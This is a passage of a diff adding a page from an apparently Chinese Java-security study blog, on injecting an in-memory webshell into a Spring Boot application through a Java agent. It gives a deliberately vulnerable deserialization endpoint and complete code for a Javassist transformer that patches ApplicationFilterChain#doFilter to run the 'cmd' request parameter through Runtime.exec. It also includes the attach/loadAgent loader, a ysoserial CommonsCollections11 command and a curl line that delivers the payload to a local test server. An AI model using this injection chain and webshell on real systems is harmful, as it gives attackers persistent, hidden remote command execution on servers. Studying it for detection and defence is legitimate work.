+            System.out.println(&quot;agentArgs ==&gt; &quot; + agentArgs);
+            System.out.println(&quot;isRetransformClassesSupported ==&gt; &quot; + inst.isRetransformClassesSupported());
+
+            DefineTransformer transformer = new DefineTransformer();
+            inst.addTransformer(transformer, true);
+            System.out.println(&quot;agentmain loaded&quot;);
+
+            boolean found = false;
+            for (Class&lt;?&gt; clazz : inst.getAllLoadedClasses()) {
+                if (&quot;moon5.fun.premian.Hello&quot;.equals(clazz.getName())) {
+                    found = true;
+                    System.out.println(&quot;target ==&gt; &quot; + clazz.getName());
+                    System.out.println(&quot;modifiable ==&gt; &quot; + inst.isModifiableClass(clazz));
+
+                    if (inst.isModifiableClass(clazz)) {
+                        inst.retransformClasses(clazz);
+                        System.out.println(&quot;retransform done&quot;);
+                    }
+                }
+            }
+
+            if (!found) {
+                System.out.println(&quot;target class not found&quot;);
+            }
+        } catch (Throwable e) {
+            e.printStackTrace();
+        }
+    }
+}</code></pre></figure>
+<font style="color:rgb(82, 95, 127);">注意：如果要拦截已经加载过的类，addTransformer必须加true，否则只能拦截首次加载的类</font>
+<p><strong>DefineTransformer</strong></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun.instrumentation;
+
+import java.lang.instrument.ClassFileTransformer;
+import java.lang.instrument.IllegalClassFormatException;
+import java.security.ProtectionDomain;
+
+public class DefineTransformer implements ClassFileTransformer {
+    @Override
+    public byte[] transform(ClassLoader loader, String className, Class&lt;?&gt; classBeingRedefined, ProtectionDomain protectionDomain, byte[] classfileBuffer) throws IllegalClassFormatException {
+        System.out.println(className);
+        return new byte[0];
+    }
+}</code></pre></figure>
+<p>注意：如果不修改字节码的话，必须返回null，不能返回空字节数组</p>
+<p>注意：如果是修改已经被JVM加载过的字节码的话，需要在MF中设置&lt;font style="color:rgb(82, 95, 127);"&gt;Can-Retransform-Classes: true 或 Can-Redefine-Classes: true&lt;/font&gt;</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">Can-Retransform-Classes 是否支持类的重新替换
+Can-Redefine-Classes 是否支持类的重新定义</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">Manifest-Version: 1.0
+Main-Class: moon5.fun.agentmain.AgentMain
+Agent-Class: moon5.fun.instrumentation.DemoTest
+Can-Retransform-Classes: true</code></pre></figure>
+<p>重新attach，成功拦截</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1779504806827-46a58607-a779-49ea-a5a9-63f322f7e36e.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h2 id="agent内存马注入">Agent内存马注入<a class="anchor" href="#agent内存马注入" aria-hidden="true">#</a></h2>
+<p>我们知道一般情况下目标JVM都是已经启动了的，所以在大多数情况中我们用到的都是agentmain</p>
+<p>要实现内存马注入，第一件事就是找到一个类中的某个方法，这个方法必须满足下面两个条件：</p>
+<ul><li>该方法一定会被执行</li><li>不会影响正常的业务逻辑</li></ul>
+<h3 id="利用条件">利用条件<a class="anchor" href="#利用条件" aria-hidden="true">#</a></h3>
+<ul><li>能对目标 JVM 做 Attach</li><li>进程权限足够，通常同用户或管理员</li><li>目标 JVM 支持 Instrumentation</li><li>Agent JAR 的 MANIFEST 正确，含 Agent-Class 和 agentmain</li><li>目标环境没做 attach 限制或加固</li><li>JDK/依赖版本兼容</li><li>能够上传jar包</li><li>具有RCE或者反序列化入口</li></ul>
+<h3 id="springboot">springboot<a class="anchor" href="#springboot" aria-hidden="true">#</a></h3>
+<p>我们都学过Filter内存马，肯定都知道在我们的请求到达servlet之前，会经过Filter，以此来对我们的请求进行过滤</p>
+<font style="color:rgb(82, 95, 127);">doFilter 函数作用是依次调用 Filter 链上的 Filter，所以 doFilter 函数是一定会被调用的</font>
+<font style="color:rgb(82, 95, 127);">同时在 ApplicationFilterChain#doFilter 中还封装了我们用户请求的 request 和 response ，那么如果我们能够注入该方法，那么我们不就可以直接获取用户的请求，将执行结果写在 response 中进行返回</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1779505530889-67db11e7-1b0a-4b36-b9c1-0ac73e74c6b5.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>新建一个带有反序列化漏洞的sprintboot项目，编写Demo</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun.controller;
+
+import jakarta.servlet.http.HttpServletRequest;
+import jakarta.servlet.http.HttpServletResponse;
+import org.springframework.web.bind.annotation.*;
+
+import java.io.InputStream;
+import java.io.ObjectInputStream;
+
+@RestController
+public class Web {
+
+    @ResponseBody
+    @RequestMapping(&quot;/cc11&quot;)
+    public String cc11(HttpServletRequest request, HttpServletResponse response) throws Exception {
+        InputStream is = request.getInputStream();
+        ObjectInputStream ois = new ObjectInputStream(is);
+        ois.readObject();
+        return &quot;OK!!!&quot;;
+    }
+    
+    @ResponseBody
+    @RequestMapping(&quot;/&quot;)
+    public String demo(HttpServletRequest request, HttpServletResponse response) {
+        return &quot;This is Demo&quot;;
+    }
+}</code></pre></figure>
+<p>添加cc和javassist依赖</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">      &lt;dependency&gt;
+            &lt;groupId&gt;commons-collections&lt;/groupId&gt;
+            &lt;artifactId&gt;commons-collections&lt;/artifactId&gt;
+            &lt;version&gt;3.2.1&lt;/version&gt;
+        &lt;/dependency&gt;
+        &lt;dependency&gt;
+            &lt;groupId&gt;org.javassist&lt;/groupId&gt;
+            &lt;artifactId&gt;javassist&lt;/artifactId&gt;
+            &lt;version&gt;3.30.2-GA&lt;/version&gt;
+        &lt;/dependency&gt;</code></pre></figure>
+<h4 id="反序列化注入">反序列化注入<a class="anchor" href="#反序列化注入" aria-hidden="true">#</a></h4>
+<font style="color:rgb(82, 95, 127);">主要步骤如下：</font>
+<ol><li>&lt;font style="color:rgb(82, 95, 127);"&gt;编写 agent.jar 从而实现 org.apache.catalina.core.ApplicationFilterChain#doFilter 进行字节码修改&lt;/font&gt;</li><li>&lt;font style="color:rgb(82, 95, 127);"&gt;利用 cc11 的反序列化漏洞将我们的加载代码打进去，然后使其执行来加载我们的 agent.jar&lt;/font&gt;</li></ol>
+<font style="color:rgb(82, 95, 127);"></font>
+<font style="color:rgb(82, 95, 127);">首先注册我们的 DefineTransformer ，然后遍历已加载的 class，如果存在的话那么就调用 retransformClasses 对其进行重定义</font>
+<p><strong>&lt;font style="color:rgb(82, 95, 127);"&gt;AgentMain&lt;/font&gt;</strong></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun.filterAgent;
+
+import moon5.fun.instrumentation.DefineTransformer;
+
+import java.lang.instrument.Instrumentation;
+
+public class AgentMain {
+    public static final String className = &quot;org.apache.catalina.core.ApplicationFilterChain&quot;;
+
+    public static void agentMain(String agentArgs, Instrumentation inst) {
+        inst.addTransformer(new DefineTransformer(), true);
+        for (Class clazz : inst.getAllLoadedClasses()) {
+            if (className.equals(clazz.getName())) {
+                if (inst.isModifiableClass(clazz)) {
+                    try {
+                        inst.retransformClasses(clazz);
+                    } catch (Exception e) {
+                        e.printStackTrace();
+                    }
+                }
+            }
+        }
+    }
+}</code></pre></figure>
+<p><strong>DefineTransformer</strong></p>
+<font style="color:rgb(82, 95, 127);">对 transform 拦截的类进行 if 判断，如果被拦截的 classname 等于 ApplicationFilterChain 的话那么就对其进行字节码动态修改</font>
+<font style="color:rgb(82, 95, 127);">这里利用 insertBefore ，将其插入到前面，从而减少对原程序的功能破坏</font>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun.filterAgent;
+
+import javassist.ClassPool;
+import javassist.CtClass;
+import javassist.CtMethod;
+
+import java.security.ProtectionDomain;
+
+public class DefineTransformer {
+
+    public static final String ClassName = &quot;org.apache.catalina.core.ApplicationFilterChain&quot;;
+
+    public byte[] transform(ClassLoader loader, String className, Class&lt;?&gt; classBeingRedefined, ProtectionDomain protectionDomain, byte[] classfileBuffer) {
+        className = className.replace(&quot;/&quot;,&quot;.&quot;);
+        if (className.equals(ClassName)){
+            System.out.println(&quot;Find the Inject Class: &quot; + ClassName);
+            ClassPool pool = ClassPool.getDefault();
+            try {
+                CtClass c = pool.getCtClass(className);
+                CtMethod m = c.getDeclaredMethod(&quot;doFilter&quot;);
+                m.insertBefore(&quot;javax.servlet.http.HttpServletRequest req =  request;\n&quot; +
+                        &quot;javax.servlet.http.HttpServletResponse res = response;\n&quot; +
+                        &quot;java.lang.String cmd = request.getParameter(\&quot;cmd\&quot;);\n&quot; +
+                        &quot;if (cmd != null){\n&quot; +
+                        &quot;    try {\n&quot; +
+                        &quot;        java.io.InputStream in = Runtime.getRuntime().exec(cmd).getInputStream();\n&quot; +
+                        &quot;        java.io.BufferedReader reader = new java.io.BufferedReader(new java.io.InputStreamReader(in));\n&quot; +
+                        &quot;        String line;\n&quot; +
+                        &quot;        StringBuilder sb = new StringBuilder(\&quot;\&quot;);\n&quot; +
+                        &quot;        while ((line=reader.readLine()) != null){\n&quot; +
+                        &quot;            sb.append(line).append(\&quot;\\n\&quot;);\n&quot; +
+                        &quot;        }\n&quot; +
+                        &quot;        response.getOutputStream().print(sb.toString());\n&quot; +
+                        &quot;        response.getOutputStream().flush();\n&quot; +
+                        &quot;        response.getOutputStream().close();\n&quot; +
+                        &quot;    } catch (Exception e){\n&quot; +
+                        &quot;        e.printStackTrace();\n&quot; +
+                        &quot;    }\n&quot; +
+                        &quot;}&quot;);
+                byte[] bytes = c.toBytecode();
+                // 将 c 从 classpool 中删除以释放内存
+                c.detach();
+                return bytes;
+            } catch (Exception e){
+                e.printStackTrace();
+            }
+        }
+        return new byte[0];
+    }
+}</code></pre></figure>
+<p>通过mvn进行打包</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">    &lt;build&gt;
+        &lt;plugins&gt;
+            &lt;plugin&gt;
+                &lt;groupId&gt;org.apache.maven.plugins&lt;/groupId&gt;
+                &lt;artifactId&gt;maven-jar-plugin&lt;/artifactId&gt;
+                &lt;version&gt;3.4.2&lt;/version&gt;
+                &lt;configuration&gt;
+                    &lt;includes&gt;
+                        &lt;include&gt;moon5/fun/filterAgent/AgentMain.class&lt;/include&gt;
+                        &lt;include&gt;moon5/fun/filterAgent/DefineTransformer.class&lt;/include&gt;
+                    &lt;/includes&gt;
+                    &lt;archive&gt;
+                        &lt;manifestEntries&gt;
+                            &lt;Agent-Class&gt;moon5.fun.filterAgent.AgentMain&lt;/Agent-Class&gt;
+                            &lt;Can-Retransform-Classes&gt;true&lt;/Can-Retransform-Classes&gt;
+                            &lt;Can-Redefine-Classes&gt;true&lt;/Can-Redefine-Classes&gt;
+                        &lt;/manifestEntries&gt;
+                    &lt;/archive&gt;
+                &lt;/configuration&gt;
+            &lt;/plugin&gt;
+        &lt;/plugins&gt;
+    &lt;/build&gt;</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">mvn clean package</code></pre></figure>
+<p>至此我们的agent.jar就编写完成了</p>
+<p>之后我们通过反序列化将agent.jar加载进去，大致思路为获取到jvm的pid号后，调用loadAgent方法将agent.jar注入进去</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">try{
+    java.lang.String path = &quot;/Users/xxxxx/Desktop/java/AgentMain/target/AgentMain-1.0-SNAPSHOT-jar-with-dependencies.jar&quot;;
+    java.io.File toolsPath = new java.io.File(System.getProperty(&quot;java.home&quot;).replace(&quot;jre&quot;,&quot;lib&quot;) + java.io.File.separator + &quot;tools.jar&quot;);
+    java.net.URL url = toolsPath.toURI().toURL();
+    java.net.URLClassLoader classLoader = new java.net.URLClassLoader(new java.net.URL[]{url});
+    Class/*&lt;?&gt;*/ MyVirtualMachine = classLoader.loadClass(&quot;com.sun.tools.attach.VirtualMachine&quot;);
+    Class/*&lt;?&gt;*/ MyVirtualMachineDescriptor = classLoader.loadClass(&quot;com.sun.tools.attach.VirtualMachineDescriptor&quot;);
+    java.lang.reflect.Method listMethod = MyVirtualMachine.getDeclaredMethod(&quot;list&quot;,null);
+    java.util.List/*&lt;Object&gt;*/ list = (java.util.List/*&lt;Object&gt;*/) listMethod.invoke(MyVirtualMachine,null);
+
+    System.out.println(&quot;Running JVM list ...&quot;);
+    for(int i=0;i&lt;list.size();i++){
+        Object o = list.get(i);
+        java.lang.reflect.Method displayName = MyVirtualMachineDescriptor.getDeclaredMethod(&quot;displayName&quot;,null);
+        java.lang.String name = (java.lang.String) displayName.invoke(o,null);
+        // 列出当前有哪些 JVM 进程在运行 
+        // 这里的 if 条件根据实际情况进行更改
+        if (name.contains(&quot;com.vuln.demo.DemoApplication&quot;)){
+            // 获取对应进程的 pid 号
+            java.lang.reflect.Method getId = MyVirtualMachineDescriptor.getDeclaredMethod(&quot;id&quot;,null);
+            java.lang.String id = (java.lang.String) getId.invoke(o,null);
+            System.out.println(&quot;id &gt;&gt;&gt; &quot; + id);
+            java.lang.reflect.Method attach = MyVirtualMachine.getDeclaredMethod(&quot;attach&quot;,new Class[]{java.lang.String.class});
+            java.lang.Object vm = attach.invoke(o,new Object[]{id});
+            java.lang.reflect.Method loadAgent = MyVirtualMachine.getDeclaredMethod(&quot;loadAgent&quot;,new Class[]{java.lang.String.class});
+            loadAgent.invoke(vm,new Object[]{path});
+            java.lang.reflect.Method detach = MyVirtualMachine.getDeclaredMethod(&quot;detach&quot;,null);
+            detach.invoke(vm,null);
+            System.out.println(&quot;Agent.jar Inject Success !!&quot;);
+            break;
+        }
+    }
+} catch (Exception e){
+    e.printStackTrace();
+}</code></pre></figure>
+<p>java文件中只需要上面的代码片段，因为需要将其注入到doFilter中</p>
+<p>这里我们使用二次开发的yso来快速生成payload</p>
+<p><a href="https://github.com/KpLi0rn/ysoserial" target="_blank" rel="noopener noreferrer">https://github.com/KpLi0rn/ysoserial</a></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">java -jar .\ysoserial-0.0.6-SNAPSHOT-all.jar CommonsCollections11 codefile:F:\JavaLearing\agent\src\main\java\moon5\fun\filterAgent\Test.java &gt; .\out\agent.ser</code></pre></figure>
+<p>利用curl直接打进去</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">curl -v &quot;http://127.0.0.1:10008/cc11&quot; --data-binary &quot;@./out/agent.ser&quot;</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1779522011901-b397c614-b2db-4f69-ab5b-135ea7a78ded.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1779522031179-43861879-3dd5-484f-8f62-9e7180aa9032.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer">成功注入进去了</p>
+<p>测试是否可以命令执行</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1779522158763-2d8a2c01-e8a9-484e-92c1-b63376f75002.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+  </div>
+  <div class="pager"><a class="pager-item prev" href="zp8v7bpnkf6cvvn2.html"><span>← 更新一篇</span><b>FastJson 高版本Bypass</b></a><a class="pager-item next" href="kmzt5pgx9b0a7or8.html"><span>更早一篇 →</span><b>Unsafe 反射Bypass</b></a></div>
+</article>
+<aside class="toc-wrap"><div class="toc" id="toc"><p class="toc-title">本页目录</p><ul><li class="toc-l2"><a href="#简介">简介</a></li><li class="toc-l2"><a href="#ltfont-stylecolorrgb82-95-127gt实现premian方法ltfontgt">&amp;lt;font style=&quot;color:rgb(82, 95, 127);&quot;&amp;gt;实现premian方法&amp;lt;/font&amp;gt;</a></li><li class="toc-l2"><a href="#实现agentmain方法">实现agentmain方法</a></li><li class="toc-l3"><a href="#ltfont-stylecolorrgb102-102-102gtvitualmachineltfontgt">&amp;lt;font style=&quot;color:rgb(102, 102, 102);&quot;&amp;gt;VitualMachine&amp;lt;/font&amp;gt;</a></li><li class="toc-l3"><a href="#attacher">attacher</a></li><li class="toc-l2"><a href="#动态修改字节码">动态修改字节码</a></li><li class="toc-l3"><a href="#addtransformer">addTransformer</a></li><li class="toc-l3"><a href="#ltfont-stylecolorrgb82-95-127gtclassfiletransformerltfontgt">&amp;lt;font style=&quot;color:rgb(82, 95, 127);&quot;&amp;gt;ClassFileTransformer&amp;lt;/font&amp;gt;</a></li><li class="toc-l3"><a href="#getallloadedclassesismodfiableclasses">getAllLoadedClasses/isModfiableClasses</a></li><li class="toc-l3"><a href="#retransformclasses">retransformClasses</a></li><li class="toc-l3"><a href="#ltfont-stylecolorrgb82-95-127gtdemoltfontgt">&amp;lt;font style=&quot;color:rgb(82, 95, 127);&quot;&amp;gt;Demo&amp;lt;/font&amp;gt;</a></li><li class="toc-l2"><a href="#agent内存马注入">Agent内存马注入</a></li><li class="toc-l3"><a href="#利用条件">利用条件</a></li><li class="toc-l3"><a href="#springboot">springboot</a></li></ul><a class="toc-top" href="#top">↑ 回到顶部</a></div></aside>
+</main>
+<footer class="footer">
+  <div class="footer-wave" aria-hidden="true">
+    <svg viewBox="0 0 1440 60" preserveAspectRatio="none"><path d="M0,32 C240,4 420,56 700,34 C960,14 1180,54 1440,26 L1440,60 L0,60 Z"/></svg>
+  </div>
+  <div class="footer-inner">
+    <div class="footer-brand">
+      <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+      <div><b>月笔记</b><p>moon 的 Java 安全学习笔记：反序列化、利用链、代码审计、内存马、RASP 与 Web 安全实战。</p></div>
+    </div>
+    <div class="footer-links">
+      <a href="../notes/index.html">全部笔记</a>
+      <a href="../about.html">关于本站</a>
+      <a href="https://www.yuque.com/jiangyueshi-xoot8/eptvim" target="_blank" rel="noopener noreferrer">语雀原站 ↗</a>
+      <a href="../feed.xml">RSS</a>
+    </div>
+    <p class="footer-meta">© 2026 moon · 由 <code>build.py</code> 生成 · 笔记同步自语雀</p>
+  </div>
+  <div class="footer-cat" aria-hidden="true">
+  <svg viewBox="0 0 132 104">
+    <defs>
+      <linearGradient id="fcf" x1="0" y1="0" x2="0.8" y2="1">
+        <stop offset="0" stop-color="#2b3155"/><stop offset="1" stop-color="#12162c"/>
+      </linearGradient>
+    </defs>
+    <path d="M36 46 27 14l26 12z" fill="url(#fcf)"/>
+    <path d="M96 46 105 14 79 26z" fill="url(#fcf)"/>
+    <path d="M38 43 33 22l18 9z" fill="#ff9cc0"/>
+    <path d="M94 43 99 22 81 31z" fill="#ff9cc0"/>
+    <path d="M66 26c-24 0-41 17-41 38 0 21 18 34 41 34s41-13 41-34c0-21-17-38-41-38z" fill="url(#fcf)"/>
+    <g class="fc-eyes">
+      <ellipse cx="49" cy="60" rx="10.5" ry="11.5" fill="#fff"/>
+      <ellipse cx="83" cy="60" rx="10.5" ry="11.5" fill="#fff"/>
+      <ellipse cx="49" cy="62" rx="6.4" ry="7.4" fill="#1b2038"/>
+      <ellipse cx="83" cy="62" rx="6.4" ry="7.4" fill="#1b2038"/>
+      <circle cx="51.6" cy="57.4" r="2.3" fill="#dff4ff"/>
+      <circle cx="85.6" cy="57.4" r="2.3" fill="#dff4ff"/>
+    </g>
+    <circle cx="31" cy="76" r="6" fill="#ff8fc0" opacity=".45"/>
+    <circle cx="101" cy="76" r="6" fill="#ff8fc0" opacity=".45"/>
+    <path d="M66 74l4.2 3.6-4.2 3.6-4.2-3.6z" fill="#ff7fb0"/>
+    <path d="M28 68H16M30 76l-11 3M104 68h12M102 76l11 3" fill="none" stroke="#4a5074" stroke-width="2" stroke-linecap="round"/>
+    <ellipse cx="50" cy="97" rx="12" ry="6" fill="#1a1f39"/>
+    <ellipse cx="82" cy="97" rx="12" ry="6" fill="#1a1f39"/>
+  </svg>
+</div>
+</footer>
+<button class="to-top" id="toTop" type="button" aria-label="回到顶部">↑</button>
+<div class="search-modal" id="searchModal" hidden>
+  <div class="sm-backdrop" data-search-close></div>
+  <div class="sm-panel" role="dialog" aria-modal="true" aria-label="站内搜索">
+    <div class="sm-input-row">
+      <span class="sm-icon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></span>
+      <input id="searchInput" type="text" placeholder="搜索标题、分类或正文…" autocomplete="off" spellcheck="false">
+      <kbd>Esc</kbd>
+    </div>
+    <div class="sm-results" id="searchResults"></div>
+    <div class="sm-foot"><span><kbd>↑</kbd><kbd>↓</kbd> 选择</span><span><kbd>Enter</kbd> 打开</span><span id="searchHint">全文检索</span></div>
+  </div>
+</div>
+<script src="../assets/app.js" defer></script>
+</body>
+</html>
